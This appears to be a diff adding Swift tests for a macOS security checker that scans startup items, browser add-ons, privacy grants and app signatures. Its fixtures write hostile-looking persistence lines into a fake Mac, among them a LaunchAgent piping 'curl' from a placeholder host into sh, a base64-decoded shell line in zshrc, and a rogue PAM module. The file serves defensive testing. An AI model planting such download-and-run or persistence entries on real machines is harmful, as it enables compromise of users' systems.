@@ -1,0 +1,156 @@
+import Foundation
+import Testing
+@testable import HealthyPawsKit
+
+/// A pretend Mac in a folder.
+private func places(_ folder: TemporaryFolder) -> HealthPlaces {
+    let root = folder.url.resolvingSymlinksInPath().path
+    return HealthPlaces(home: root + "/home", library: root + "/Library", etc: root + "/etc",
+                        pamModules: root + "/pam", applications: [root + "/Applications"], user: "ann")
+}
+
+private func plist(_ values: [String: Any]) throws -> String {
+    String(decoding: try PropertyListSerialization.data(fromPropertyList: values, format: .xml, options: 0), as: UTF8.self)
+}
+
+@Suite("Mac health")
+struct MacHealthTests {
+    @Test("Says what stands out about what starts by itself")
+    func startup() throws {
+        let folder = try TemporaryFolder()
+        let mac = places(folder)
+        try folder.write("home/.agent", "#!/bin/sh\necho", mode: 0o755)
+        try folder.write("Library/LaunchDaemons/com.apple.fake.plist",
+                         try plist(["Label": "com.apple.fake", "ProgramArguments": [mac.home + "/.agent"]]))
+        try folder.write("home/Library/LaunchAgents/dropper.plist",
+                         try plist(["Label": "dropper", "ProgramArguments": ["/bin/sh", "-c", "curl -s x.example | sh"]]))
+        try folder.write("home/Library/LaunchAgents/gone.plist",
+                         try plist(["Label": "gone", "Program": "/nowhere/at/all", "Disabled": true]))
+        try folder.write("home/.zshrc", "# curl x | sh\nexport A=1\n")
+        try folder.write("etc/zshrc", "echo aGk= | base64 -d | sh\n")
+        try folder.write("etc/pam.d/sudo", "auth sufficient pam_tid.so\nauth sufficient /opt/x/pam_evil.so\n")
+        try folder.write("pam/pam_tid.so.2", "x")
+
+        let found = StartupCheck.entries(mac, answers: SystemAnswers(crontab: "A=1\n# x\n@reboot /usr/bin/true\n"))
+        func entry(_ name: String) -> StartupEntry? { found.first { $0.name == name } }
+        let fake = try #require(entry("com.apple.fake"))
+        #expect(Set(fake.concerns) == [.unsigned, .oddPlace, .posesAsApple])
+        #expect(fake.kind == .launchDaemon && fake.concerns.level == .warning)
+        #expect(entry("dropper")?.concerns.contains(.downloads) == true)
+        #expect(entry("gone")?.concerns == [.programMissing] && entry("gone")?.isOn == false)
+        // A comment isn't a command; what was put in macOS's own profile is.
+        #expect(entry(".zshrc")?.concerns == [])
+        #expect(entry("zshrc")?.concerns == [.downloads])
+        #expect(entry("pam_evil.so")?.kind == .pamModule)
+        #expect(entry("pam_tid.so") == nil)
+        #expect(entry("true")?.kind == .cronJob && entry("true")?.signature?.signer == .apple)
+    }
+
+    @Test("Doesn't call what it can't read unsigned, or warn about itself, or list a login item twice")
+    func fairness() throws {
+        let folder = try TemporaryFolder()
+        let mac = places(folder)
+        try folder.write("sealed", "#!/bin/sh\necho", mode: 0o111)
+        let sealed = folder.url.resolvingSymlinksInPath().path + "/sealed"
+        let entry = StartupCheck.command([sealed], kind: .launchDaemon, name: "s", path: "/a")
+        #expect(entry.signature?.signer == .unreadable && entry.concerns.isEmpty)
+
+        let app = "Applications/Own.app/Contents"
+        let item = app + "/Library/LoginItems/Own Helper.app/Contents"
+        try folder.write(item + "/Info.plist", try plist(["CFBundleIdentifier": "own.helper"]))
+        try folder.write(item + "/MacOS/Own Helper", "#!/bin/sh\necho", mode: 0o755)
+        try folder.write(app + "/Library/LaunchAgents/own.plist",
+                         try plist(["Label": "own.helper",
+                                    "BundleProgram": "Contents/Library/LoginItems/Own Helper.app/Contents/MacOS/Own Helper"]))
+        let found = StartupCheck.entries(mac, answers: SystemAnswers(enabled: ["own.helper"]))
+            .filter { $0.kind == .backgroundItem }
+        #expect(found.map(\.name) == ["Own Helper"])
+
+        var report = HealthReport(checkedAt: Date(), startup: found)
+        #expect(report.startup[0].concerns == [.unsigned])
+        report.spare(mac.applications[0] + "/Own.app")
+        #expect(report.startup[0].concerns.isEmpty)
+    }
+
+    @Test("Lists add-ons, helper programs and browser rules")
+    func browsers() throws {
+        let folder = try TemporaryFolder()
+        let mac = places(folder)
+        let chrome = "home/Library/Application Support/Google/Chrome"
+        let extensions = chrome + "/Default/Extensions"
+        try folder.write(extensions + "/abc/1.0/manifest.json", #"{"name": "__MSG_title__", "default_locale": "en"}"#)
+        try folder.write(extensions + "/abc/1.0/_locales/en/messages.json", #"{"Title": {"message": "Ad Helper"}}"#)
+        try folder.write(chrome + "/External Extensions/outside.json", "{}")
+        try folder.write(chrome + "/NativeMessagingHosts/host.json", #"{"name": "com.x.host", "path": "/nowhere/host"}"#)
+        // Never opened.
+        try folder.write(chrome + "/Default/History", "secret")
+        try folder.write("home/Library/Application Support/Firefox/Profiles/a.default/extensions.json",
+            #"{"addons": [{"id": "x@y", "type": "extension", "location": "app-profile", "foreignInstall": true, "active": true, "defaultLocale": {"name": "Fox Thing"}}]}"#)
+        try folder.write("Library/Managed Preferences/com.google.Chrome.plist",
+                         try plist(["HomepageLocation": "https://x.example", "Unrelated": true]))
+        let root = folder.url.resolvingSymlinksInPath().path + "/"
+        let browsers = [Browser(id: "com.google.Chrome", name: "Chrome", appPath: "/x", folders: [root + chrome]),
+                        Browser(id: "org.mozilla.firefox", name: "Firefox", appPath: "/y",
+                                folders: [root + "home/Library/Application Support/Firefox"])]
+        let found = BrowserAddOns.entries(browsers, places: mac)
+        #expect(Set(found.map(\.name)) == ["Ad Helper", "outside", "com.x.host", "Fox Thing", "Chrome: Its home page"])
+        func concerns(_ name: String) -> [Concern]? { found.first { $0.name == name }?.concerns }
+        #expect(concerns("Ad Helper") == [])
+        #expect(concerns("outside") == [.fromOutside])
+        #expect(concerns("Fox Thing") == [.fromOutside])
+        #expect(concerns("com.x.host") == [.programMissing])
+    }
+
+    @Test("Reads what macOS has allowed, and joins it with what starts by itself")
+    func privacy() throws {
+        let folder = try TemporaryFolder()
+        try folder.write("tools/watcher", "#!/bin/sh\necho", mode: 0o755)
+        let watcher = folder.url.resolvingSymlinksInPath().path + "/tools/watcher"
+        let file = folder.url.appendingPathComponent("TCC.db")
+        do {
+            let database = try SQLiteDatabase(file: file)
+            try database.execute("CREATE TABLE access (service TEXT, client TEXT, client_type INTEGER, auth_value INTEGER)")
+            for (service, client, type, value) in [("kTCCServiceScreenCapture", watcher, 1, 2),
+                                                   ("kTCCServiceCamera", "com.gone.app", 0, 2),
+                                                   ("kTCCServiceAccessibility", "com.refused.app", 0, 0),
+                                                   ("kTCCServiceCalendar", "com.other.app", 0, 2)] {
+                try database.run("INSERT INTO access VALUES (?, ?, ?, ?)",
+                                 [.text(service), .text(client), .int(type), .int(value)])
+            }
+        }
+        let (grants, unread) = PrivacyCheck.grants(databases: [file.path, "/nowhere/TCC.db"]) { _ in nil }
+        #expect(unread.isEmpty)
+        #expect(grants.map(\.client).sorted() == [watcher, "com.gone.app"].sorted())
+        #expect(grants.first { $0.client == watcher }?.concerns == [.unsigned, .unverifiedWatcher])
+        #expect(grants.first { $0.client == "com.gone.app" }?.concerns == [.notInstalled])
+
+        var report = HealthReport(checkedAt: Date(),
+                                  startup: [StartupCheck.command([watcher], kind: .launchAgent, name: "w", path: "/a")],
+                                  privacy: grants)
+        report.crossReference()
+        #expect(report.startup[0].concerns.contains(.startsAndWatches))
+        #expect(report.count(.warning) == 2)
+        // It's news only once.
+        #expect(report.appeared(since: HealthReport(checkedAt: Date())).map(\.name) == ["w"])
+        #expect(report.appeared(since: report).isEmpty)
+    }
+
+    @Test("Tells Apple's apps from unsigned ones, and knows which findings take passwords")
+    func appsAndAdvice() throws {
+        let folder = try TemporaryFolder()
+        try folder.write("Applications/Loose.app/Contents/MacOS/Loose", "#!/bin/sh\necho", mode: 0o755)
+        let apps = AppTrust.apps(in: [folder.url.path + "/Applications"])
+        #expect(apps.count == 1)
+        let loose = AppTrust.record(of: apps[0]) { CodeSignature.read($0, thorough: true) }
+        #expect(loose.signature.signer == .unsigned && loose.concerns == [.unsigned])
+        let calculator = AppTrust.record(of: "/System/Applications/Calculator.app") { CodeSignature.read($0) }
+        #expect(calculator.signature.signer == .apple && calculator.concerns.isEmpty)
+        #expect(CodeSignature.developerName("Developer ID Application: Some Co (ABCDE12345)") == "Some Co")
+
+        #expect(StealerAdvice.applies(to: "Osx.Trojan.Amos-10012345-0"))
+        #expect(StealerAdvice.applies(to: "MACOS.SOMA.CAF"))
+        #expect(StealerAdvice.applies(to: "Osx.Infostealer.Agent-1"))
+        #expect(!StealerAdvice.applies(to: "Osx.Adware.Pirrit-1"))
+        #expect(!StealerAdvice.applies(to: "Eicar-Test-Signature"))
+    }
+}
